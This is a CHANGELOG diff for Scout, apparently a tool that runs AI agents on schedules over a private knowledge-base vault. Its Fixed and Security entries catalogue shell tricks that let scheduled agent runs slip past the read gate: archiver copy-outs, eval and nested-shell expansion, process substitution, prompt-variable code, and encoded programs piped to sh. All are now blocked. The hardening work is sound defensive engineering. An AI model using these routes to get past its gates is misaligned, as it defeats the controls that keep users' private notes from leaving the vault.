+  mistake audit, connector health, channels, lab, change map, decision logs, nav history, archives, and the
+  files kb-lint's `log_globs` lists) are refused at any depth. So is any note that
+  anyone but you and that agent reads: a shared file, a federation scope, someone else's note, an agent's own
+  note, or a note another agent reads. The review list and the accept output say who reads the note.
+- An accepted observation's `about` is no longer a private search term. Before, it became the private note's
+  title, so an agent could redact any entity it named from every agent's mirror and get your outbound text
+  naming it refused. New notes get the title `Observation <ULID>` and keep `about` under its own key, and an
+  agent note's name, aliases and title are no longer private terms, so notes accepted earlier are fixed without
+  being rewritten. `inbox review audit` counts them.
+- Commits the delegate inbox makes (`inbox: …`) are in their own `agent_accepted` lane in the changes map, so
+  accepted agent text holding a marker line no longer counts as your inline comment or your engagement. A run's
+  commit stays in its run's lane whatever its subject says. Agents' `changes` read such a commit's subject as
+  "edited", never the proposal or your decision.
+- Over MCP, every refused note edit gets one answer, judged only on the lines the agent is shown, so no answer
+  tells it what a line it can't see holds.
+- Checking a note edit needs markdown-it-py with linkify-it-py in the engine's venv (`markdown-it-py[linkify]`, a
+  new dependency). An existing editable venv doesn't pick it up from a `git pull`: until it does, every agent
+  note edit is refused at accept, and `scoutctl bootstrap doctor` warns with the fix. `/scout-update` now runs
+  `scripts/install-venv.sh --if-stale`, which installs a missing declared dependency in place (keeping what
+  else the venv holds), and says so when it can't (offline, say); to fix a venv by hand, run
+  `bash <plugin-root>/scripts/install-venv.sh --if-stale`. The Scout MCP server has its own venv
+  (`~/.scout-mcp`), which the doctor can't see: there, without the parser, `propose_note_edit` answers
+  `server_incomplete` and asks for the server to be reinstalled.
+- **A delegate's live reads serve exactly what its mirror would hold** (`engine/scout/delegate_view.py`).
+  `scoutctl mcp serve`'s `get`, `search`, `related`, `links`, `list`, `info` and `changes`, `scoutctl query`,
+  and every `scoutctl kb` command read as a `delegate:<id>` (`read`, `search` with or without `--ranked`,
+  `files`, `stat`, `classify`, `policy`, the graph commands) used to read the working tree: text the owner hadn't
+  committed, and lines naming a note hidden from that delegate, which its mirror leaves out. They now run over
+  the delegate's view: the same plan of `HEAD` its mirror sync builds, kept under the vault's git directory and
+  rebuilt when `HEAD`, the config, the owner's trust grants, the shared-reads ledger or the engine change. The
+  view's key and its plan read one snapshot of the config and the grants. A view that can't be built (the
+  committed `scout-config.yaml` doesn't list the delegate yet, a folder that can't be written) refuses the read
+  (exit 3, `view_unavailable`). `changes` shows a delegate only the notes in its view, every commit subject as
+  `edited` and no author. `kb delta` lists a delegate only the paths in its view, with the same subject and no author, and refuses
+  `--diff`. `kb policy` shows a delegate its view's policy, never the other delegates or the folders kept from it,
+  and refuses a delegate reader that has no view.
+  Owner, autonomous and `elsewhere` readers, and the owner's own trusted `profile: owner` agent, read the vault
+  as before.
+- **A delegate's agent is never read as `elsewhere` instead** (`engine/scout/kb/agent_query.py`): an agent the
+  live `scout-config.yaml` doesn't list is refused (`view_unavailable`) rather than served the working tree as
+  an `elsewhere` reader when any committed version of the config listed it (removing a delegate never widens
+  what its token reads), when the live config or the one at `HEAD` is missing or can't be read, or when the MCP
+  server holds the agent's inbox clone.
+- **A delegate's proposed note edit is checked against the note as committed** (`propose_note_edit`): an
+  uncommitted note is denied as a missing one is, and text on an uncommitted line no longer changes the answer.
+- **No delegate is served a note's `subject:` frontmatter key** (`engine/scout/delegate_mirror.py`,
+  `redact_lines`): the mirror and every live read drop it with the lines under it, and a note that sets it in
+  a form a line can't remove (a flow mapping) is left out.
+
+### Performance
+- **`kb backlinks` and the graph commands read a note index instead of the whole vault** (`engine/scout/kb/note_index.py`, `engine/scout/kb/wikilinks.py`, #940). A derived SQLite file per vault, kept outside the vault in the owner's `~/.local/state/scout/scout-note-index/` (a folder runs can't write or read: both layers of the run gate protect it), keeps each note's body links and link names, keyed by path and stat, and is refreshed for the notes that changed since the last call. `kb backlinks` no longer reads every note or loads the ontology; `kb related`, `traverse`, `entity`, `query` and the other graph commands reuse the stored graph while no KB note, the schema or the privacy policy changed since the last two calls. Answers are the same as before: privacy labels still come from the privacy index and filter every row, links resolve through one shared resolver (the export's), and a narrowed reader's graph is never stored. Deleting the file is safe; a corrupt or older one is rebuilt, and a busy or unwritable one, or one reached through a symlink or hard link, makes the call answer without it. Scheduled runs never use it: there every call answers without it, as before. One behaviour change: `kb backlinks` (and `FilesBackend.backlinks`) no longer fails with a `KBError` when the KB root is outside the vault or the schema is malformed, since it no longer loads the ontology; the graph commands still report both. On a synthetic 12,000-note vault, `kb backlinks` takes 0.3 s instead of 1.9 s, and `kb related` 0.2 s instead of 0.4 s while nothing changed (as before when a note changed since the last call).
+
+### Documentation
+- **Every environment variable Scout reads is listed, with a generated reference page** (#943). `engine/scout/env_registry.py` names each `SCOUT_*` variable the engine, hooks, run scripts, run prompts and the desktop app read, and the host variables Scout uses (including the ones that decide which paths the run gates protect), with what each does, its default, who sets it and whether a scheduled run can change it; `python -m scout.scripts.env_reference` renders it as `docs/reference/environment.md` at the repo root. A test fails when the code reads a variable the registry does not list, when the registry lists one nothing reads, or when the page is stale. Nothing reads the registry at run time, and no variable behaves differently.
+- **Event triggers and Telegram replies say they are off by default, and how to turn them on** (`README.md`, `engine/scout/docs/connectors/telegram-setup.md` §8, and the `scout.triggers` and `scout.telegram_inbound` docstrings). Both are finished, but nothing fires until `<vault>/.scout-state/triggers.yaml` exists; the docs give the file, `scoutctl trigger validate` to check it, and how to turn it off again. The Telegram setup doc no longer says Scout is outbound only.
+- **`docs/architecture/` is marked historical.** Each file now opens with a note that it describes plugin version 0.9.0 and where the current state is documented. The diagrams themselves are unchanged.
+
+## [0.18.35] - 2026-12-13
+
+### Added
+- **A vault's own brain rules live in `phases.local/`, and the brain's drift is measured** (#929). Runs used to grow `SKILL.md`, `DREAMING.md`, `RESEARCH.md` and `RESPOND.md` in place, so a long-running vault followed a brain that shared little with the one the engine assembles and the evals test, and nothing measured the gap.
+  - Every assembly appends `phases.local/<KIND>/*.md` (plain Markdown, in file-name order) after the shipped phases and custom-connector sections, under one `Local Rules` heading that wins over an earlier section it contradicts, except the privacy, governance, approval, rollback and guardrail rules, which no local rule overrides. Upgrades keep the overlay and reassemble it. Symlinked, hard-linked, oversized or non-UTF-8 rule files, and a folder spelled in another case (`PHASES.LOCAL/`), are left out and reported. A vault with no `phases.local/` assembles exactly as before (`engine/scout/scripts/brain_overlay.py`).
+  - `scoutctl phases apply-local` folds a changed overlay into the brain files without a plugin upgrade, through the upgrade's own three-way merge, so edits made to a brain file directly are kept. It never writes a sidecar: a brain file whose plugin phases changed since its last assembly, or whose rules don't merge cleanly, waits for `/scout-update`. A scheduled run may call it while holding the session lock.
+  - The brain phases now tell runs to write their rules to `phases.local/` and run `apply-local`, not to edit the assembled files. The changes map counts a `phases.local/` commit as a brain edit (tested and undoable), and the governance backstop judges `phases.local/` rules like brain files (in any case of the folder's name, and untracked or `.gitignore`'d ones too), since an upgrade (never judged) folds them in.
+  - `scoutctl phases drift` reports, per brain file, the share of its bytes that its last assembly (with the overlay) did not produce. `bootstrap doctor` notes the figures when any file has drifted and warns at 20% or more, when `phases.local/` holds rules its brain file doesn't carry yet, when a rule file is left out, or when one isn't committed (the Changes tab shows a local rule only once it is). Its lines are grouped like the rest of the Health panel's. Run health raises a `brain.drift` finding at the same 20% (upkeep with a known fix), and Scout.app words it plainly.
+  - The eval harness takes `--brain-file [NAME=]PATH` (`eval.sh run` and `build`) to run a scenario against a named brain file, such as a vault's actual `SKILL.md`, instead of the assembled one; its vault folder is rewritten to the fixture's. Results are labelled `brain`.
+- Every run has an id. `scoutctl schedule tick`, Run now, `schedule run-once`, the heartbeat and a trigger mint it when they start a runner and hand it over in `SCOUT_RUN_ID`; a runner started by hand mints its own. The run log names it (`=== run id: … ===`), and the run ledger (`run-outcomes.jsonl`), connector-call rows, `session-tokens.jsonl` rows and the run's lease carry it as `run_id`, so the rows one run wrote can be found together. Rows written before have none and still read (#941).
+- `.scout-logs/run-events.jsonl` times each step of a run: one `start` and one `end` row for the run itself, the lock, the lease, each gate and pre-session hook, the session, the outcome and the steps after it, with the run id, the status (`ok`, `failed` with the exit code, or the run's outcome) and how long it took. A run killed mid-step leaves a start with no end. The file is append-only, never written through a link, starts each row on its own line, and is capped at 2 MiB with one rotated copy (#941).
+- `.scout-logs/engine-errors.jsonl` keeps the exceptions the engine catches and goes on from, starting with the hooks and the session index, which dropped them before: where it was caught, the exception's type, its errno name, the types it was raised from, and its traceback as file, line and function, with the run id. It never keeps what the exception said, and its paths are scrubbed (the engine's and vault's folders cut, any other folder shown as `<path>`). Capped at 1 MiB with one rotated copy. `scoutctl bootstrap doctor` notes how many the last 7 days hold and the newest's time, type and place (#941).
+
+### Changed
+- **Health problems are sorted by what they ask of you** (`engine/scout/health_groups.py`,
+  `engine/scout/doctor_items.py`). Every run-health finding now says which `check` it comes from, its
+  `group` (`broken`, `waiting`, `fix`, `guarded` or `fyi`) and an `action` the app can offer, and
+  `scoutctl bootstrap doctor --json` adds `items`: every error, warning (reviewed ones included) and note
+  as a grouped item, less the lines run health already reports. An engine push Scout's checks stopped is
+  `guarded`, not red, unless one schedule keeps asking (three times or more in seven days; each push event
+  now records its run's slot); a push stopped because it carried a secret waits for you. A restored
+  integrity break waits instead of turning red, unless any recent run's change is still there; rate-limited
+  runs are for your information; and the unbrokered-commit and broker-unavailable warnings point at the
+  kept vault edit that `/scout-update` can't replace. The doctor's own verdict and exit code don't change,
+  and on the first check after upgrading, a red finding that only moved to a lower group sends no
+  "recovered" message.
+
+### Fixed
+- **A scheduled run can't copy the vault out with macOS's, Java's or Python's own archivers any more**
+  (`engine/scout/kb/raw_read.py`, `engine/scout/kb/live_run.py`, `engine/scout/kb/program_reads.py`,
+  `hooks/prefilter.sh`). The KB read gate refused `tar cf x.tar .` from the vault but let the same copy-out
+  through as `xar -cf x.xar .`, `pkgbuild --root . … x.pkg`, `productbuild --root . / x.pkg`,
+  `aa archive -d . -o x.aar`, `hdiutil create -srcfolder . x.dmg`, `hdiutil makehybrid -o x.iso .` (and of a disk image, whatever its name),
+  `pkgutil --flatten . x.pkg`, `jar cf x.jar .` (and `jar @argfile` and `hdiutil makehybrid -plistin`, whose contents the gate can't see, however the shell builds the word),
+  `python3 -m zipfile -c x.zip .`, `python3 -m tarfile -c x.tar .` and `python3 -m zipapp . -o x.pyz`, and an
+  extract or listing of an archive in the vault as `aa extract`, `hdiutil attach|convert|burn|udifderez` (a `file://` image URL included, whatever its host or fragment), `pkgutil --expand`,
+  `jar xf|tf`, `zipsplit`, `zipcloak`, `python3 -m zipfile -e|-l` or `python3 -m tarfile -e|-l|-t` (and
+  `python3 -m gzip -d`). Python's modules count however they are started: as a package's `__main__`
+  (`-m zipfile.__main__`), behind a module that runs another (`-m runpy`, `-m cProfile -m`, `-m profile -m`,
+  `-m pdb -m`, `-m trace --module`, nested to any depth), from `ipython -m`, or by the other names a python goes by
+  (`python3-intel64` and `python3.11-intel64` as macOS installs them, `python3.13t`, `python3.7m`, `pythonw`, and a
+  copy of python named `python3-config`); `python3-config` given only its own flags (`--prefix`, `--includes`, …)
+  stays allowed. An `aa` option the gate doesn't know denies, since it may take the folder as its value. Most of these never reached the Python gate: the shell pre-filter now sends
+  xar, pkgbuild, productbuild, aa, hdiutil, pkgutil, jar, zipsplit, zipcloak, ipython and those pythons there, and
+  the gate judges what each packs (the folders and files it archives) as tar's, and each archive it extracts or
+  lists as `tar -x` and `tar -t`'s. The same archivers on folders and archives outside the KB are still allowed,
+  and so is `mkbom`, whose bill of materials holds file names, modes and checksums but no note's text.
+- **A scheduled run can't hide a KB read in a value it expands into `eval` or a nested shell's program**
+  (`engine/scout/kb/live_run.py`, `engine/scout/hooks/kb_read_gate.py`). The shell expands `$v` in `eval "echo $v"` and
+  `bash -c "echo $v"` before it parses the program, so `v='$(cat <glob for a KB note>)'; eval "echo $v"`, or `v='; cat
+  <glob>'`, ran the `cat` while the gate read it as quoted data. The same held for `sh -c`, `zsh -c`, `trap`, `emulate
+  -c`, a shell fed on its stdin (a pipe, a here-string, an unquoted here-document, `bash -s`, `/dev/stdin`, `source
+  <(…)` or zsh's `=(…)`, or a shell or interpreter inside a `>(…)` the command writes into: `echo "$v" > >(sh)`, where
+  only echo, printf, cat and tee may write, and a `<(…)` the writer copies is judged too), `env -S`, and a command word
+  the gate can't read (`$c "echo $v"`). The gate now allows an expansion in that text only when it knows the value holds
+  no code: a number, `HOME`, `USER` or `TMPDIR`, or a variable the command sets only to plain literal text (letters,
+  digits, spaces and `_./@%+,:=^-`, no quote, operator, glob or `$`) or to other such values. Anything else is denied: a
+  command's output but for a number, `read` input, a positional parameter, `PWD`, a loop over a glob, a value a builtin
+  sets, `${…}` with an operator or flag, and an expansion that joins with the text beside it into a substitution. So are
+  an unquoted glob in a word the shell parses again (`eval echo docs/*`, zsh's `(a|b)`, bash's `@(…)`, and `^`, `#` and
+  `~` once the command may turn on zsh's extendedglob, however spelled or built, matched by `setopt -m`, through the
+  `options` array, or by sourcing a file); `{}` or xargs' `-I` string inside a `-c` program behind find, xargs, parallel
+  (any `{…}`, or its `-I` string) or fd's `-x`/`-X`, however the `{}` is quoted (a file name put into code); a `((` that
+  isn't arithmetic (bash and zsh run it as nested subshells); an unquoted script operand (`bash $f`, which may split
+  into `-c` and a program); and a quoted one followed by words or fed on stdin (`f=-c; bash "$f" '…'`), unless the
+  command sets it to a script's path, never a device such as `/dev/stdin`, never `$HOME` with an operator
+  (`${HOME:+-c}`) and never a `HOME` or `TMPDIR` the command sets. What a command writes into a `>(…)` that runs code is
+  read as that shell's piped input, so a literal or encoded program there (`printf '\143…' > >(sh)`, `echo … | tee
+  >(bash)`) is judged as the command it is. A coprocess that is a shell, an interpreter or another code reader such as
+  `ed` (`coproc bash; print -p '…'`) is denied outright: what the command writes to it runs as code. A single-quoted
+  program (`bash -c 'echo "$v"'`), an escaped `\$v`, a value passed as an argument (`bash -c '…' _ "$v"`, `-exec sh -c
+  '…"$1"' _ {}`), a script's path (`bash "$f"`, `f=scripts/x.sh; bash "$f" arg`, `bash scripts/$s.sh`), literal xargs
+  input from an `echo` the command doesn't redefine, `HEAD~1` and `issue#12` in bash, a quoted here-document and values
+  such as `v=docs` or `d="$HOME/x"` stay allowed.
+- **A scheduled run's shell program is read wherever its words put it** (`engine/scout/kb/live_run.py`). The KB
+  read gate let two kinds of shell program through unread:
+  - A script given as a process substitution: `sh <(printf 'cat …')`, `. <(…)`, `source <(…)`, `bash <(echo …)`,
+    `bash -x <(…) a`, zsh's `sh =(…)` and `sh <<(…)`, a brace word holding one (`sh {<(…),}`), a shell or
+    `source /dev/stdin` reading one as its stdin (`sh < <(…)`, also `source -- /dev/stdin`), a startup file (`bash --rcfile <(…) -i`,
+    `--init-file`, `BASH_ENV=<(…)`, `ENV=<(…) sh -i`, also under `env`), and `python3 <(…)`, `python3 - <
+    <(…)`, `perl <(…)`, `uv run python <(…)`. A shell's is now judged as its writer piped into it is (`printf …
+    | sh`): what `printf` and `echo` print, their escapes decoded, is the program, with the shell's own
+    arguments as its `$1`…. An interpreter's is judged as the inline program those print, decoded (`python3 -c
+    …`, `perl -e …`), so it gets the same checks as one written inline. Any other writer (`cat`, `curl`,
+    `base64 -d`, a pipeline ending in `tr`, several commands) is one the gate can't read, and is refused, and so
+    is a script word that may name a substitution through a variable (`for s in <(…); do sh $s; done`,
+    `a=<(…) sh -c 'sh $a'`), or may name stdin when that is one (`x=/dev/stdin; sh $x < <(…)`). An fd path is
+    read with its slashes and `.` steps folded (`/dev/fd//63`, `/dev/./stdin`, `/dev/fd/00`, `/../dev/stdin`), and a shell or
+    `source` given stdin's device that way or through a variable (`d=/dev; bash "$d/stdin"`,
+    `d=/dev/fd/; bash "${d}0"`) runs its stdin as commands; a variable that names another device is refused, and so is a glob or brace word
+    that may name a path under `/dev` or `/proc` (`/dev/std?n`, `/dev/**/stdin`, `/dev/fd/[3]`, `/dev/{stdin,}`). An interpreter's options are read
+    as far as the gate models them (all of Python's; each other's inline-program and a few plain flags), and past
+    one it doesn't (`ruby -E UTF-8`, `node --title t`, `php -d x=y`, a script-running module such as `python3 -m
+    cProfile`, or a value of one that loads code such as `node -r <(…)`), every substitution is judged as a
+    script it may run, as the inline program it decodes to without the interpreter's options (`python3 -c …`).
+    `bun run <(…)` and `bun --silent run <(…)` are read as `deno run <(…)` is. zsh's `=(…)` is now read as a process
+    substitution wherever it starts a word, and its `<<(…)` as `< <(…)` wherever it stands outside quotes.
+  - A `-c` program behind options the gate miscounted: zsh's glued `-oNAME` (`zsh -oextendedglob -c …`),
+    `-c -` and `-c --`, and clusters with an option value (`bash -euo pipefail -c …`). The gate now reads
+    options as each shell does (zsh takes the rest of `-oNAME` as the name; bash and dash take the next word
+    for each `o`/`O`; `sh` and `ksh` both ways), and refuses the call when a word before the program holds an
+    expansion it can't fill in (`-o$o`, `--${o}glob`, a backquote or `$(…)`), or when the word in its script's
+    place holds one that may expand to options: an unknown `$f` with words after it, a positional the commands may set (`f() { bash "$1"; }; f -s`, zsh's `() { … } -s` and `$argv`, a `for x;`
+    loop's variable, `f() { . "$1"; }; f /dev/stdin`), an array's or the
+    arguments' words (`f=(-c …); zsh $f[@]`, `${f:-x}`, `${(Q)f}`, `set -- -c …; zsh "$@"`), zsh's splitting
+    forms (`$=x`, `${(s:,:)x}`)
+    or a command substitution's output (`zsh $(printf -- '-c …')`). A script word that starts with a literal
+    (`./$f`) or a variable and a `/` (`"$HOME/x.sh"`) is still read as a script, a variable the command set is
+    read with its values (`f=x.sh; bash "$f"`, `o=extendedglob; zsh -o$o -c 'echo hi'` stay allowed), and so is
+    a glob that can only name a script (`for f in *.sh; do sh "$f"; done`).
+- Scheduled runs' gates read zsh's brace groups written without blanks (`{cat x}`, `{bash} <<< …`, `f(){sh}`) as the groups zsh runs, so a note read, a `--no-verify` commit, a run-variable change or a background launched inside one is judged like any other command; before, the gate took `{cat` for one word and let the command through. A compound command's here-strings and here-documents now reach the commands in it: a `{ …; }` or `( … )` group (`{ bash; } <<< 'cat x'`), `if … fi`, the loops, `case … esac`, `repeat N { …; }` and `… always { …; }`, together with an `echo` or `printf` piped into it, joined as zsh joins them (a `<<-` here-document without its leading tabs); a compound command piped into by anything the gate can't read, beside its own input, is refused unchecked. A function's body, `sh -c`, `eval` and a wrapped command read the here-strings and here-documents of the line that runs them (`f <<< 'cat x'`), as they already read a pipe. A compound command given more than 32 of them is refused unchecked.
+- **A scheduled run's hook now refuses gh's other writers that name no path, with a message that says what
+  still works** (`engine/scout/kb/live_run.py`, `engine/scout/hooks/kb_read_gate.py`, `hooks/prefilter.sh`).
+  `gh skill install|add` (`gh skills …` too), `gh skill update` and `gh skill publish` (but for a `--dry-run`;
+  `publish --fix` rewrites skills) write an agent's skills folder in the vault (`.agents/skills`, `.claude/skills`…)
+  or in the home folder; `gh repo set-default` (and `--unset`) writes the repository's `.git/config`; and
+  `gh copilot` runs the Copilot CLI, another agent, downloading it into gh's data folder first if it isn't
+  installed (`--remove` deletes that copy). The write gate and the run sandbox refused what they write; the hook now
+  refuses the command itself, judged as #910 judges gh's settings writers (by name, path and letter case, behind
+  wrappers, shells and chains, with a subcommand the shell fills in or expands counted as a write, and a
+  `--dry-run`/`--view` that a later `=false` or a word the gate can't read may undo counted as off). gh's reads still
+  pass: `gh skill list|ls`, `search`, `preview|show`, `update`/`publish --dry-run`, `gh repo set-default --view`,
+  `gh repo view|list`, `--help` on any of them, and `gh copilot --help` and `gh help copilot`. An option's value
+  written as the next word is no flag (`gh skill publish --tag --dry-run` publishes). A word before gh's command
+  word that may make `copilot` (spelling it, a brace list or zsh group that does, or a glob that may match the name, a zsh
+  qualifier or `**/` included) is now
+  refused too, since copilot runs with whatever words follow it.
+- The scheduled-run KB read gate judges text piped into a shell in the folder the command's earlier `cd`s left
+  it in (`cd <folder> && printf 'cat <note>' | sh` was let through where `cd <folder> && cat <note>` was denied),
+  and the same for `$(…)` bodies, function bodies and what `sh -c`, `eval` and `emulate` run. Nested code keeps
+  `$OLDPWD` and the `pushd` stack (`x=$(cd -; cat <note>)`), and after a `cd` to a folder the gate can't place
+  (`cd "$(pwd)"`) it is also judged from where the shell may already be.
+- A line break (or a blank or comment line) after `|`, `|&`, `&&` or `||` no longer ends the pipeline or list
+  for the gate: `printf … |` then `sh` on the next line is judged as `printf … | sh`.
+- The gate treats every command in a pipeline member that is a subshell, a `{ …; }` group, an `if`/`while`/`for`/
+  `until` body, or a function as reading the pipe (`printf … | (true; sh)`, `| { true; sh; }`, `| f`), as it does
+  code run with that stdin (`| sh -c 'true; sh'`, `| eval …`, `| timeout 5 sh`, `| env sh`, `| echo "$(sh)"`)
+  and what a command writes into `>(…)` (`printf … > >(sh)`, `| tee >(sh)`).
+- **A scheduled run can't hide a KB read in a value the shell evaluates again** (`engine/scout/kb/live_run.py`,
+  `engine/scout/hooks/kb_read_gate.py`). Arithmetic reads a variable's value as an expression and bash expands an
+  array subscript in it, so `x='a[$(cat <glob for a KB note>)]'; echo $((x))` ran the `cat` while the gate read it as
+  quoted data; `(( x ))`, `let`, an integer variable, `[[ $x -eq 0 ]]`, `${b[x]}`, `${s:x}` and `a=([x]=1)` did the
+  same, with the builtin's name or option quoted too (`'let'`, `declare '-i'`, `declare -a 'a=([x]=1)'`); zsh
+  evaluates `x='$(…)'` in arithmetic itself; zsh's `${(e)v}`, `${(%)v}`, `${~v}` (nested too), `$v` under GLOB_SUBST
+  (a glob qualifier `*(e.…)` runs code) and `print -P` under PROMPT_SUBST, bash's `${!x}` and `${v@P}`, and
+  `[[ -v $x ]]` read a value again outside it; a prompt runs its value (`PS4='$(…)'; set -x`, or `PS4=$x`, which
+  stores x's text, or `PS4=$1`), under any spelling of the name (`$'PS\x34'`, `env -u X 'PS4=…'`, and an `env`
+  word the gate can't place, such as an `env -S '…'` that starts a shell, sets a prompt or expands, counts as one, and
+  the program an `env -S` value runs is judged like any command (`… | env -S 'nice xargs env'`);
+  `env -S 'FOO=1 ls'` passes; `env` counts by its path or escaped, and wherever it stands in a command,
+  behind `exec`, `timeout`, `arch`, `find -exec` or a word built as the command runs; an env `xargs` feeds its words
+  from input counts as one too, however the input reaches it (`|&`, a group, a process substitution, a coprocess, a
+  function called later; `env` as a folder or a name, `ls env`, `sudo env | grep X`, `python3 -m venv env`, passes), and so do a
+  quoted `PS4=…`, `PROMPT_COMMAND=…` or other name a shell reads, whatever program takes it (`sudo 'PS4=…' bash`), an
+  exported bash function (`BASH_FUNC_x%%=…`) and an `arch -e` value built as the command runs, wherever `arch` stands, after an option
+  built as the command runs, or named by a variable (`a=arch; $a -e "$x"`), a loop, pieces of variables or an array;
+  a command whose program is built from variables counts as possibly env or arch, and `for c in ls wc; do $c "$f"`
+  passes); an interactive bash
+  runs `PROMPT_COMMAND`, now walked like a trap's command; and zsh's `functions[precmd]=$v` and hook arrays built
+  from values name code the gate never sees. A run can't start an interactive bash or zsh (`-i`, `-o interactive`)
+  that reads commands from a here-string, a here-document, a pipe or a file: its prompts and hooks run around them.
+  One given `-c` runs that string with no prompt and still passes (`bash -i -c '…'`), unless it is given a startup
+  file (`--rcfile /dev/stdin`, or `ENV`, `ZDOTDIR` or `HOME` named in the command); `bash "$f"` with `f` only ever
+  a script's path runs that script, and a `$(ls … | head -1)` feeds no shell outside it. A shell by a versioned name
+  (`bash5`, `zsh-5.9`) counts as one, and the hook's shell pre-filter now sends it to Python (`hooks/prefilter.sh`). The zsh options
+  count only as `setopt`, `set -o`, `emulate` (and its `-o`), `zsh -o` or `options` set them, and a name built as
+  the command runs counts as on. Now the gate denies a command in which arithmetic or one of those expansions reads, by name or through another
+  variable's value, a variable whose value holds a `$`, a backtick, a process substitution or a code-running glob
+  qualifier as written, or one the gate can't read (a command's output but for a number, `read` input); and
+  arithmetic on a command's output or a positional parameter. Variables don't outlive a Bash call, and a value
+  carried in a file comes back as one the gate can't read. grep's count is no number once the command names
+  `GREP_OPTIONS`. Counters (`let i=$i+1`), array indices (`${!a[@]}`), literal numbers and numbers from `wc -l`,
+  `grep -c` or `date +%s` stay allowed, and line numbers from a grep pattern with escapes (`"^- \[ \]"`) now pass the
+  PATH rule too; in 50 recent runs the one command that rule refused now passes, and none is newly denied.
+
+### Security
+- A scheduled run can no longer hand a knowledge-base folder or note to a program the run gate has no read model for (an archiver or disk-image tool it doesn't know, any other binary). Each operand of such a program is judged as a path it may read, and so is each path it spells inside it: an option's glued value (`-iFILE`), the value of `--option=value`, a response file's `@FILE`, a `file://` URL (percent-encoded too), each part of a `src:dst` or `a,b` value, and each path or word inside an option's text whatever the option (`-o 'shell cat knowledge-base/…'`, `-q "… file('knowledge-base/…')"`, `-c 'cd knowledge-base; …'`). A note whose name has spaces (`my\ note.md` too), and an operand with spaces around it, are judged too. One that is a KB folder or note that exists is denied. A binary run by its path is judged by its name, a path a prefix assignment hands a program (`BASH_ENV=…`, `ENV=… sh -i`) is judged the same way, as is a shell or interpreter startup file set alone or exported (`export BASH_ENV=…`), and `trash` and `date -f` (which reads a file) are no longer taken to read nothing. A path that doesn't exist yet, one outside the KB, one the gate can't work out, a message option's text that names the KB in no path (`-m 'see knowledge-base docs'`, `--title`, `--grep`), and a script run by its path keep their current handling.
+- A Python program in a scheduled run that archives a folder holding the knowledge base (`shutil.make_archive` of `.`, `..`, `os.curdir` or `action-items`, including its default of the current folder, a `tarfile` archive's `.add` of one, and `zipfile.main`/`tarfile.main` asked to create an archive of one) is denied, as `tar -czf x .` and `shutil.copytree(".", …)` already were, also when the module is imported under another name (`import shutil as s`, `__import__("shutil")`). The setup and statements given to `python3 -m timeit` (also under `-m cProfile`) are judged as Python run as written, like a `-c` program, and `python3 -m code` and `-m asyncio` as a program read from stdin.
+- A program the run gate can't name (an unknown binary, or a script run by its path) that is handed a program naming the knowledge base in a path or a string of its own, as the value of an option that takes code (`-c`, `-e`, `--eval`…) or as a here-document it reads its program from, is denied in a scheduled run: it may be an interpreter under another name (`./mypython -c '…'`, `python3-config - <<X`), whose program the gate can't read. Text that only mentions the knowledge base is not a program for this rule.
+- An interpreter program (`python3 -c`, `perl -e`, `ruby -e`, `node -e`, `awk`…, or an expanding here-document, here-string or `echo … |` it reads its program from) that the shell fills in is judged as it runs: the run gate puts in the values it can vouch for (a variable the command sets once, plainly, to plain path characters; `$PWD` as the gate tracks it, unless the command moves in a way it doesn't follow (`builtin cd`, `pushd`, `cd -P`, `set -P`, `cdable_vars`, a `cd` in a function), the folder's real path isn't plain, or the command has any other `$` or backquote in it, and `$HOME`; `$USER`, `$LOGNAME`, `$TMPDIR` and `$SHELL` from the environment, unless the command hands a nested shell its own; `${v:-word}` with a plain word) and the read checks judge the program that makes (`f=system; python3 -c "os.$f(…)"` is `os.system(…)`). Any other expansion denies it in a scheduled run, as does any variable once the command could set it in a way the gate doesn't follow (`v+=`, `${v:=…}`, `read v`, `source`, `eval`, `trap`, `unset`, a nameref…).
+
+## [0.18.34] - 2026-12-11
+
+### Changed
+- **`kb search` ranks its results** (#926): files with the most matching lines come first (counted in powers of two), then the most recently changed; a file's lines stay in order. When the 200-match cap bites, each top-level folder still keeps a share, now of its best-ranked files. `--order path` gives the old order by path.
+- **`kb files` prints at most 500 paths** (#926). Every folder keeps a share, and closing lines say how many were left out, per folder, and how to narrow (a more specific `--glob`), raise the cap (`--max-files N`, 0 = no limit) or lift it (`--all`). `--json` still lists every file unless `--max-files` is given, so the scripts that parse it are unchanged. Every phase and skill step that lists one folder (context notes, session-log shards, a meeting series, Lab run logs and checkpoints, scout-ask's project and folder listings) passes `--all`, so a flat folder with more than 500 notes is still listed whole; a test holds every such step to that. The kb-deep-work phase lists `knowledge-base/` a folder at a time.
+- **`scoutctl bootstrap doctor` notes when scheduled runs have no `rg` binary** (#926): it reads the PATH from the schedule-tick plist, and Claude Code's shell function named `rg` doesn't count.
+
+### Fixed
+- **`kb search` finds the same lines with `rg` and without it** (#926). Without `rg`, a file that ended in a line break gained an empty last line, so `^$` or `x*` matched a line that isn't there. With `rg`, `needle$` missed a line ending in `\r\n`, although the line it prints ends in `needle`: `rg` now runs with `--crlf`. One gap remains around a lone `\r` in the middle of a line (old Mac line endings), where `$`, `.`, `[^x]` and `\s` still differ between the two. A new test checks that both engines find the same lines for a range of patterns wherever `rg` is installed.
+- **`kb search`'s closing lines never name a file** (#926): a file in the vault root that a capped search left out was named on its own in the "Left out, by top-level folder" line, without the `[private]` marker it carries everywhere else. Such files now count as `(top level)`, and `kb files`' closing lines likewise name folders only.
+- `scoutctl auth setup-token` no longer waits forever. A setup left in a terminal tab stops after 30 minutes with nothing stored and says how to retry; `--timeout SECONDS` sets another limit, up to a day. It also stops when the process that started it goes away. Either way it stops the `claude setup-token` it started, by that process's pid, and puts the terminal's settings back. The same limit applies to `--stdin` when the pipe never closes. Before, a forgotten setup kept running for days and held the sign-in lock, so the app's "Sign in with Claude" reported busy (#928).
+- `scoutctl bootstrap doctor` lists scoutctl processes that have run for over 2 hours, with their pid, age and command name (`scoutctl auth setup-token`, never the rest of the command line), and a `claude setup-token` that old with no scoutctl around it. A scoutctl sign-in (`auth setup-token`, `sign-in` or `login`) that old is a warning, because it holds the sign-in lock; anything else is a note. A program that only mentions scoutctl, such as a Claude prompt naming the fix, isn't listed, nor is an interactive `claude` given a prompt that starts with "setup-token". The doctor only reads `ps` and never stops a process (#928).
+- Three leftovers in how the Stop hook keeps `.scout-logs/session-tokens.jsonl` (follow-up to #962):
+  - Fewer rows from other writers are lost while the file is rewritten. A row another writer is halfway through is waited for, up to a quarter of a second, and finished in the file before it is replaced. The check for new rows now runs just before the replacement. Rows that still arrive late, and a row appended because the file's lock stayed busy, are never glued onto another row.
